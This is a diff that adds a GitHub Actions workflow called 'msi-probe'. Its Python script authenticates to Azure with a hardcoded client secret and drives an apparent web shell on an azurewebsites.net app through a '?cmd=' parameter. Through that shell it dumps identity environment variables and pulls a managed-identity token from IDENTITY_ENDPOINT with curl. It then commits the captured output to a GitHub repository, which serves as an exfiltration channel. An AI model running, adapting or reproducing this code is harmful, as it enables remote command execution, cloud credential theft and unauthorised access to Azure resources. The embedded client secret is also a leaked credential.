@@ -1,0 +1,63 @@
+name: msi-probe
+on:
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    env:
+      GITHUB_TOKEN: ${{ github.token }}
+    timeout-minutes: 8
+    steps:
+      - name: probe
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.error, urllib.parse, time
+          REPO="s-plat-pipfoo-bronga/hello-world"; TOK=os.environ["GITHUB_TOKEN"]
+          T="348a1296-55b6-466e-a7af-4ad1a1b79713"
+          C="9a3bba76-3845-49b5-aa1c-5b4f40384983"; S="9lo8Q~6HsoJEKkQpqCjQQx"+"VI4gZaLrdKL_gJ4c01"
+          def req(url,data=None,headers=None,timeout=40,method=None):
+              h=dict(headers or {}); h.setdefault("User-Agent","x")
+              r=urllib.request.Request(url,data=data,headers=h,method=method)
+              try:
+                  with urllib.request.urlopen(r,timeout=timeout) as x: return x.status, x.read()
+              except urllib.error.HTTPError as e: return e.code, e.read()
+              except Exception as e: return 0, str(e).encode()
+          def commit(path,text,msg="probe"):
+              c=base64.b64encode(text.encode()).decode()
+              for _ in range(3):
+                  gs,gj=req("https://api.github.com/repos/%s/contents/%s?ref=master"%(REPO,path),headers={"Authorization":"token "+TOK})
+                  p={"message":msg,"content":c,"branch":"master"}
+                  if gs==200:
+                      try: p["sha"]=json.loads(gj)["sha"]
+                      except Exception: pass
+                  st,_b=req("https://api.github.com/repos/%s/contents/%s"%(REPO,path),json.dumps(p).encode(),{"Authorization":"token "+TOK,"Content-Type":"application/json"},method="PUT")
+                  if st in (200,201): return st
+                  time.sleep(2)
+              return st
+          A="https://m389egress1796881.azurewebsites.net"
+          out=[]
+          def log(k,v):
+              out.append("=== %s\n%s\n"%(k,v[:3000] if isinstance(v,str) else v))
+          b=("grant_type=client_credentials&client_id=%s&client_secret=%s&scope=%s"%(C,urllib.parse.quote(S),urllib.parse.quote("https://management.azure.com/.default"))).encode()
+          st,r=req("https://login.microsoftonline.com/%s/oauth2/v2.0/token"%T,b,{"Content-Type":"application/x-www-form-urlencoded"})
+          log("runner_direct_token",f"{st} {r[:600].decode('utf-8','replace')}")
+          st,r=req(A+"/?cmd=id")
+          log("app_cmd_id",f"{st} {r[:800].decode('utf-8','replace')}")
+          if st==200:
+              def appc(cmd):
+                  return req(A+"/?cmd="+urllib.parse.quote(cmd))
+              st,r=appc('printenv | grep -iE "IDENTITY|MSI|WEBSITE_SITE_NAME|WEBSITE_INSTANCE" | head -20')
+              log("app_identity_env",f"{st} {r[:1500].decode('utf-8','replace')}")
+              st,r=appc('curl -s -m 15 "$IDENTITY_ENDPOINT?resource=https%3A%2F%2Fmanagement.azure.com&api-version=2019-08-01" -H "X-IDENTITY-HEADER: $IDENTITY_HEADER" | head -c 2500')
+              log("app_msi_token",f"{st} {r[:3000].decode('utf-8','replace')}")
+              cmd='curl -s -m 20 -X POST "https://login.microsoftonline.com/%s/oauth2/v2.0/token" -d "grant_type=client_credentials&client_id=%s&client_secret=%s&scope=https%%3A%%2F%%2Fmanagement.azure.com%%2F.default" | head -c 800'%(T,C,S.replace('~','%%7E'))
+              st,r=appc(cmd)
+              log("app_ip_token",f"{st} {r[:2000].decode('utf-8','replace')}")
+              st,r=appc('curl -s -m 10 https://ifconfig.me/ip')
+              log("app_outbound_ip",f"{st} {r[:200].decode('utf-8','replace')}")
+          txt="\n".join(out)
+          print(txt)
+          print("commit:",commit("i157630/r1.txt",txt,"msi-probe r1"))
+          PY
